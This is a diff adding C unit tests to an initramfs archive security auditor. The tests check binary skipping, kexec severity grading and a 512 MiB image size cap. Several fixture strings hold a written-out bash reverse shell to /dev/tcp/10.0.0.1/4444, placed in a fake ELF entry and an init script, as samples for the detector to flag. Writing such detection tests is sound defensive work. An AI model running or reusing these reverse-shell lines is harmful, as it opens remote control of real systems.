@@ -284,6 +284,62 @@ static void test_exec_capture_escape_attempts(void) {
     TEST_PASS("test_exec_capture_escape_attempts");
 }
 
+/* Compiled binaries are not scripts, but a "#!" script with a NUL in it still is (dash runs past NULs). */
+static void test_binary_entries_skipped(void) {
+    TEST_START("test_binary_entries_skipped");
+    static uint8_t cpio_buf[CPIO_BUF_CAP];
+    initramfs_scan_result_t res;
+    static const char elf[] = "\x7f" "ELF\x02\x01\x01\0bash -i >& /dev/tcp/10.0.0.1/4444";
+    size_t len = cpio_build(cpio_buf, "usr/lib/systemd/systemd-init", elf, sizeof(elf) - 1);
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "ELF archive audit ok");
+    ASSERT_INT_EQ(res.scripts_audited, 0, "ELF binary is not audited as a script");
+    ASSERT_INT_EQ(res.threats_detected, 0, "Strings in an ELF binary are no script finding");
+
+    static const char blob[] = "\x01\x02\0\0kexec -l /dev/tcp/";
+    len = cpio_build(cpio_buf, "conf/initramfs.bin", blob, sizeof(blob) - 1);
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Binary archive audit ok");
+    ASSERT_INT_EQ(res.threats_detected, 0, "Binary file with a NUL and no #! is skipped");
+
+    static const char script[] = "#!/bin/sh\n\0\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n";
+    len = cpio_build(cpio_buf, "init", script, sizeof(script) - 1);
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "NUL script audit ok");
+    ASSERT_TRUE(res.threats_detected >= 1, "A #! script with a NUL is still audited");
+    TEST_PASS("test_binary_entries_skipped");
+}
+
+/* kexec -l is MEDIUM (kdump loads kernels that way); a reverse shell stays CRITICAL. */
+static void test_kexec_graded_medium(void) {
+    TEST_START("test_kexec_graded_medium");
+    static uint8_t cpio_buf[CPIO_BUF_CAP];
+    initramfs_scan_result_t res;
+    static const char kdump[] = "#!/bin/sh\nkexec -l /boot/vmlinuz --initrd=/boot/initrd.img\n";
+    size_t len = cpio_build(cpio_buf, "init", kdump, sizeof(kdump) - 1);
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "kexec archive audit ok");
+    ASSERT_INT_EQ(res.threats_detected, 1, "kexec -l still reported");
+    ASSERT_INT_EQ(res.findings[0].severity, SEVERITY_MEDIUM, "kexec -l is MEDIUM");
+
+    len = cpio_build(cpio_buf, "init", G_MALICIOUS_INIT, strlen(G_MALICIOUS_INIT));
+    ASSERT_INT_EQ(initramfs_audit_buffer(cpio_buf, len, &res), BOOTO_OK, "Reverse shell audit ok");
+    ASSERT_TRUE(res.threats_detected >= 1, "Reverse shell reported");
+    for (int i = 0; i < res.threats_detected; i++)
+        ASSERT_INT_EQ(res.findings[i].severity, SEVERITY_CRITICAL, "Reverse shell stays CRITICAL");
+    TEST_PASS("test_kexec_graded_medium");
+}
+
+/* Images up to 512 MiB are read; a larger one is refused (engine error), not silently passed. */
+static void test_file_size_cap(void) {
+    TEST_START("test_file_size_cap");
+    char path[] = "/tmp/booto_initrd_cap_XXXXXX";
+    int fd = mkstemp(path);
+    ASSERT_TRUE(fd >= 0, "temp image");
+    ASSERT_TRUE(ftruncate(fd, 512L * 1024 * 1024 + 1) == 0, "sparse image past the cap");
+    close(fd);
+    initramfs_scan_result_t res;
+    ASSERT_INT_EQ(initramfs_audit_file(path, &res), BOOTO_ERR_CORRUPT_DATA, "Image past 512 MiB refused");
+    unlink(path);
+    TEST_PASS("test_file_size_cap");
+}
+
 /* An ELF file inside the archive goes through the signed YARA rules. */
 static void test_yara_on_elf_entry(void) {
     TEST_START("test_yara_on_elf_entry");
@@ -325,6 +381,9 @@ static void test_yara_on_elf_entry(void) {
 int main(void) {
     printf("\n--- Running Initramfs CPIO Auditor Tests ---\n");
     test_cpio_archive_and_script_audit();
+    test_binary_entries_skipped();
+    test_kexec_graded_medium();
+    test_file_size_cap();
     test_gzip_compressed_initramfs();
     test_microcode_plus_zstd_initramfs();
     test_truncated_and_garbage_rejected();
